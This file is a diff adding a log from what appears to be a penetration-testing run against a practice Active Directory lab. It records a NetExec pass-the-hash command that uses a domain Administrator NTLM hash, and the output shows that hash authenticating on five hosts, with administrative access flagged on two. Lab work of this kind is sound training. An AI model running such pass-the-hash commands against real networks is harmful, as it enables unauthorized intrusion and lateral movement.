@@ -1,0 +1,16 @@
+# 2026-06-27T10:25:33-10:00
+# phase: 4.5_domain-dominance
+# tag:   02_pth-administrator-north
+# command: nxc smb 192.168.56.0/24 -u Administrator -H dbd13e1c4e338284ac4e9874f7de6ef4 -d north.sevenkingdoms.local
+---
+SMB                      192.168.56.23   445    BRAAVOS          [*] Windows Server 2016 Standard Evaluation 14393 x64 (name:BRAAVOS) (domain:essos.local) (signing:False) (SMBv1:True)
+SMB                      192.168.56.11   445    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      192.168.56.10   445    KINGSLANDING     [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING) (domain:sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      192.168.56.12   445    MEEREEN          [*] Windows Server 2016 Standard Evaluation 14393 x64 (name:MEEREEN) (domain:essos.local) (signing:True) (SMBv1:True) (Null Auth:True)
+SMB                      192.168.56.22   445    CASTELBLACK      [*] Windows 10 / Server 2019 Build 17763 x64 (name:CASTELBLACK) (domain:north.sevenkingdoms.local) (signing:False) (SMBv1:None)
+SMB                      192.168.56.23   445    BRAAVOS          [+] north.sevenkingdoms.local\Administrator:dbd13e1c4e338284ac4e9874f7de6ef4
+SMB                      192.168.56.11   445    WINTERFELL       [+] north.sevenkingdoms.local\Administrator:dbd13e1c4e338284ac4e9874f7de6ef4 (Pwn3d!)
+SMB                      192.168.56.10   445    KINGSLANDING     [+] north.sevenkingdoms.local\Administrator:dbd13e1c4e338284ac4e9874f7de6ef4
+SMB                      192.168.56.12   445    MEEREEN          [+] north.sevenkingdoms.local\Administrator:dbd13e1c4e338284ac4e9874f7de6ef4
+SMB                      192.168.56.22   445    CASTELBLACK      [+] north.sevenkingdoms.local\Administrator:dbd13e1c4e338284ac4e9874f7de6ef4 (Pwn3d!)
+Running nxc against 256 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
